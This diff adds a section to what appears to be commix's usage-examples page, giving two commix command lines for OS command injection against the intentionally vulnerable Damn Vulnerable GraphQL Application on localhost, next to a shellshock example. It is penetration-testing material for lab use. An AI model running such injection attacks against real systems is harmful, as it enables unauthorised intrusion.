@@ -59,4 +59,9 @@
 
 `python commix.py --url="http://192.168.2.8/cgi-bin/status" --shellshock --proxy="192.168.2.8:3128"`
 
+#### 15. Exploiting [Damn Vulnerable GraphQL Application](https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application):
+1. OS Command Injection #1:
+`python commix.py --url="http://127.0.0.1:5000/graphql" --data='{"query":"mutation{importPaste(host:\"commixproject.com\" , port:80 , path:\"/\" , scheme:\"http\"){result}}"}'`
+2. OS Command Injection #2:
+`python commix.py --url="http://127.0.0.1:5000/graphql" --data='{"query":"query {systemDiagnostics(username:\"admin\" , password:\"admin123\" , cmd:\"test\")}"}' -p cmd`
 ***
